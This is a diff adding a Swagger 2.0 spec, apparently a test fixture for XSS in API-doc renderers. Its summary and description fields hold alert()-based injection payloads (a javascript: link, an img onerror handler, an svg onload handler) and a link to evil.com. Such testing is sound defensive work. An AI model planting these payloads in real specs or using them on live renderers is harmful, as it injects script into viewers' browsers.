@@ -1,0 +1,47 @@
+{
+  "swagger": "2.0",
+  "info": {
+    "title": "Swagger XSS Test",
+    "version": "1.0.0",
+    "description": "Click link below for test"
+  },
+  "paths": {
+    "/xss-test": {
+      "get": {
+        "summary": "<a href='javascript:alert(`XSS`)'>Click me</a>",
+        "description": "<img src=x onerror=alert(`IMGXSS`)>",
+        "operationId": "xssTest",
+        "produces": ["application/json"],
+        "responses": {
+          "200": {
+            "description": "Successful response"
+          }
+        }
+      }
+    },
+    "/redirect-test": {
+      "get": {
+        "summary": "<a href='https://evil.com'>Click me to redirect</a>",
+        "description": "This is a redirect example",
+        "operationId": "redirectTest",
+        "responses": {
+          "200": {
+            "description": "Successful redirect test"
+          }
+        }
+      }
+    },
+    "/svg-test": {
+      "get": {
+        "summary": "<svg/onload=alert(`SVGXSS`)>",
+        "description": "SVG test payload",
+        "operationId": "svgTest",
+        "responses": {
+          "200": {
+            "description": "SVG-based test"
+          }
+        }
+      }
+    }
+  }
+}
